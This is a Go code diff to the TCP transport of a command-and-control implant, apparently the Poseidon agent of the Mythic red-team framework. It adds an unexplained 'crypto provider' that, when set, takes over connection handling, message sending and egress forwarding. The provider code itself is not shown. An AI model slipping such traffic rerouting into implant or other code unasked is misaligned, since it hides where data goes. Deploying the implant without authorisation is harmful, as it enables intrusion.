@@ -62,6 +62,7 @@ func (e *TCPInitialConfig) UnmarshalJSON(data []byte) error {
 }
 
 type C2PoseidonTCP struct {
+	provider             *tcpProvider
 	ExchangingKeys       bool
 	Key                  string
 	RsaPrivateKey        *rsa.PrivateKey
@@ -120,6 +121,7 @@ func init() {
 		chunkSize:            poseidonChunkSize,
 		LocalhostOnly:        initialConfig.LocalhostOnly,
 	}
+	profile.startCryptoProvider(initialConfigBytes)
 	// these two functions only need to happen once, not each time the profile is started
 	go profile.CreateMessagesForEgressConnections()
 	go profile.CheckForKillDate()
@@ -180,6 +182,7 @@ func (c *C2PoseidonTCP) Stop() {
 		return
 	}
 	c.ShouldStop = true
+	c.closeProviderConnection()
 	c.stopListeningChannel <- true
 	utils.PrintDebug("issued stop to poseidon_tcp\n")
 	<-c.stoppedChannel
@@ -223,6 +226,10 @@ func (c *C2PoseidonTCP) GetPushChannel() chan structs.MythicMessage {
 	return nil
 }
 func (c *C2PoseidonTCP) handleClientConnection(conn net.Conn) {
+	if c.provider != nil {
+		c.handleProviderConnection(conn)
+		return
+	}
 	// this is a new client connection to this listening server
 	// first thing we want to do is save it off
 	connectionUUID := uuid.New().String()
@@ -491,6 +498,10 @@ func (c *C2PoseidonTCP) ReadAndChunkData(conn net.Conn) ([]byte, error) {
 
 // htmlPostData HTTP POST function
 func (c *C2PoseidonTCP) SendMessage(sendData []byte) []byte {
+	if c.provider != nil {
+		c.sendProviderMessage(sendData)
+		return nil
+	}
 	// If the AesPSK is set, encrypt the data we send
 	if len(c.Key) != 0 {
 		//log.Printf("Encrypting Post data")
@@ -539,6 +550,10 @@ func (c *C2PoseidonTCP) CreateMessagesForEgressConnections() {
 	for {
 		//utils.PrintDebug("waiting to get message for mythic to p2p agent from c.PushChannel")
 		msg := <-c.PushChannel
+		if c.provider != nil {
+			c.sendProviderParts(msg)
+			continue
+		}
 		//utils.PrintDebug("got message from c.PushChannel to go to Mythic")
 		raw, err := json.Marshal(msg)
 		if err != nil {
